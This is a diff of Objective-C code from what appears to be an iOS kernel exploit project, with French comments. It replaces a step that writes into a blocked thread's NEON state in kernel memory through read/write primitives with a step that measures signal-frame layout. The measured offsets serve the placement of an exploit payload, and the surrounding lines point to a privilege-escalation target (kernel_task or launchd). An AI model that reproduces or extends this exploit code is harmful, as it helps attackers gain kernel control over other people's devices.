@@ -18,6 +18,30 @@
 #import <sys/wait.h>
 #import <signal.h>
 #import <pthread.h>
+#import <ucontext.h>
+
+// v174 : capture du cadre de signal construit par le noyau.
+static volatile uint64_t v174SP, v174PC, v174MCtx, v174Neon;
+static volatile int v174Hits;
+static volatile int v174KillRc = -1;
+static pthread_t v174Target;
+
+static void v174SignalHandler(int signo, siginfo_t *info, void *ctx)
+{
+    ucontext_t *uc = (ucontext_t *)ctx;
+    v174Hits++;
+    v174SP = uc->uc_mcontext->__ss.__sp;
+    v174PC = uc->uc_mcontext->__ss.__pc;
+    v174MCtx = (uint64_t)(uintptr_t)uc->uc_mcontext;
+    v174Neon = (uint64_t)(uintptr_t)uc->uc_mcontext->__ns;
+}
+
+static void *v174HelperThread(void *arg)
+{
+    usleep(300000);
+    v174KillRc = pthread_kill(v174Target, SIGUSR2);
+    return NULL;
+}
 
 static void v167NoopSignalHandler(int signo) { (void)signo; }
 
@@ -1784,7 +1808,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v173 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v174 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1860,127 +1884,64 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S11 (v173): ecriture F2-B dans l'etat NEON d'un thread BLOQUE =====
+        // ===== S12 (v174): auto-capture de la geometrie du cadre de signal =====
         //
-        // Derniere cible d'ecriture du fork.  Le tampon NEON est sauvegarde et
-        // restaure a chaque changement de contexte : on ne l'ecrit donc JAMAIS
-        // sur le thread qui s'execute.  On cherche ici un thread BLOQUE de notre
-        // proc (etat TH_WAIT = 1 a thread+0x1f0), on lit son pointeur NEON
-        // (thread+0x118, confirme en v172), et on ecrit un qword dans q[0].
+        // Le fork calcule frameSP = (userSP - 0x3d0 - 0x80) & ~0xf et place sa
+        // charge utile a frameSP + 0x1b0, en supposant que le noyau recopie
+        // l'etat NEON a cet endroit.  Ces constantes viennent d'un iPhone17,5 :
+        // on les mesure ici sur notre appareil.
         //
-        // F2-B uniquement : la famille « zero + max » a fait paniquer le noyau en
-        // v170.  Et on restaure immediatement, puis on relit l'etat du thread
-        // pour verifier qu'il n'a pas bouge.
-        //
-        // KRW_SIGEXP=0 : lectures seules, aucune ecriture -- run temoin.
+        // AUCUNE ecriture noyau.  On installe un handler SA_SIGINFO par l'API
+        // normale, un thread auxiliaire envoie SIGUSR2 a NOTRE thread, et le
+        // handler capture ce que le noyau a construit : sp interrompu, mcontext,
+        // etat NEON.  On compare ensuite avec 0xa0 et 0x1b0.
         {
-            uint64_t headAddr = p + 0x90;
-            uint64_t rawFirst = 0;
-            uint64_t targetThread = 0;
-            uint64_t targetNeon = 0;
+            struct sigaction sa, oldSa;
+            memset(&sa, 0, sizeof(sa));
+            sa.sa_sigaction = v174SignalHandler;
+            sa.sa_flags = SA_SIGINFO;
+            sigemptyset(&sa.sa_mask);
+            int saRc = sigaction(SIGUSR2, &sa, &oldSa);
 
-            if (!safe(headAddr) ||
-                krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) !=
-                    KRWStatusOK) {
-                [self writeRunLog:@"S11 ABORT proc+0x90 illisible"];
-                goto b1b_done;
-            }
-            b1bOps++;
-            uint64_t cur = dec39(rawFirst);
-
-            for (int i = 0; i < 6 && b1bOps < B1B_BUDGET - 16; i++) {
-                if (!safe(cur)) break;
-                uint64_t pair[2] = {0, 0};
-                if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
-                    KRWStatusOK) {
-                    b1bOps++;
-                    break;
-                }
-                b1bOps++;
-                uint64_t next = dec39(pair[0]);
-                uint64_t tbase = cur - 0x5d0;
-                long long delta = (long long)(cur - thread);
-
-                if (delta != 0x5d0 && !targetThread) {
-                    uint32_t st = 0;
-                    if (safe(tbase + 0x1f0) &&
-                        krw_kreadbuf(tbase + 0x1f0, &st, sizeof(st)) ==
-                            KRWStatusOK) {
-                        b1bOps++;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S11_CAND i=%d thread=%#llx etat=%#x ops=%d",
-                            i, tbase, st, b1bOps]];
-                        if ((st & 0xff) == 0x1) {
-                            uint64_t rawNeon = 0;
-                            if (safe(tbase + 0x118) &&
-                                krw_kreadbuf(tbase + 0x118, &rawNeon,
-                                             sizeof(rawNeon)) == KRWStatusOK) {
-                                b1bOps++;
-                                uint64_t neon = dec39(rawNeon);
-                                if (safe(neon) && ((neon & 0xf) == 0)) {
-                                    targetThread = tbase;
-                                    targetNeon = neon;
-                                }
-                            }
-                        }
-                    }
-                }
-                if (!next || targetThread) break;
-                cur = next;
-            }
+            v174Target = pthread_self();
+            v174Hits = 0;
+            v174KillRc = -1;
+            v174SP = 0;
+            v174PC = 0;
+            v174MCtx = 0;
+            v174Neon = 0;
+            pthread_t helper;
+            int thRc = pthread_create(&helper, NULL, v174HelperThread, NULL);
 
             [self writeRunLog:[NSString stringWithFormat:
-                @"S11_PICK thread=%#llx neon=%#llx ops=%d",
-                targetThread, targetNeon, b1bOps]];
+                @"S12_SETUP sigaction=%d pthread_create=%d ops=%d",
+                saRc, thRc, b1bOps]];
 
-            if (targetThread && sigExp) {
-                uint64_t addr = targetNeon + 0x10;   // q[0]
-                uint64_t base = 0;
-                if (krw_kreadbuf(addr, &base, sizeof(base)) != KRWStatusOK) {
-                    b1bOps++;
-                    [self writeRunLog:@"S11 ABORT q[0] illisible"];
-                } else {
-                    b1bOps++;
-                    uint64_t armed = base ^ 0x1000ULL;
-                    int w = krw_kwrite64_f2b(addr, armed);
-                    b1bOps++;
-                    uint64_t back = 0;
-                    int r = krw_kreadbuf(addr, &back, sizeof(back));
-                    b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S11_TRY f2b w=%d r=%d q0=%#llx -> %#llx "
-                        @"attendu=%#llx ops=%d",
-                        w, r, base, back, armed, b1bOps]];
+            usleep(1500000);   // le signal arrive, le handler tourne
 
-                    int w2 = krw_kwrite64_f2b(addr, base);
-                    b1bOps++;
-                    uint64_t back2 = 0;
-                    int r2 = krw_kreadbuf(addr, &back2, sizeof(back2));
-                    b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S11_RESET f2b w=%d r=%d q0=%#llx identique=%d ops=%d",
-                        w2, r2, back2, (back2 == base) ? 1 : 0, b1bOps]];
-
-                    uint32_t st2 = 0;
-                    if (safe(targetThread + 0x1f0) &&
-                        krw_kreadbuf(targetThread + 0x1f0, &st2, sizeof(st2)) ==
-                            KRWStatusOK) {
-                        b1bOps++;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S11_STATE etat=%#x ops=%d", st2, b1bOps]];
-                    }
-                }
-            }
+            uint64_t userSP = v174SP;
+            uint64_t frameSP = (userSP - 0x3d0 - 0x80) & ~0xfULL;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S11_RESULT exp=%ld cible=%#llx ops=%d budget=%d",
-                sigExp, targetThread, b1bOps, B1B_BUDGET]];
+                @"S12_HITS hits=%d pthread_kill=%d sp=%#llx pc=%#llx "
+                @"mctx=%#llx neon=%#llx",
+                v174Hits, v174KillRc, userSP, v174PC, v174MCtx, v174Neon]];
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S12_GEOM frameSP=%#llx mctx-frameSP=%#llx neon-frameSP=%#llx "
+                @"(fork attend 0xa0 et 0x1b0)",
+                frameSP, v174MCtx - frameSP, v174Neon - frameSP]];
+
+            if (thRc == 0) pthread_join(helper, NULL);
+            sigaction(SIGUSR2, &oldSa, NULL);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S12_RESULT hits=%d ops=%d budget=%d",
+                v174Hits, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v173: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v174: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
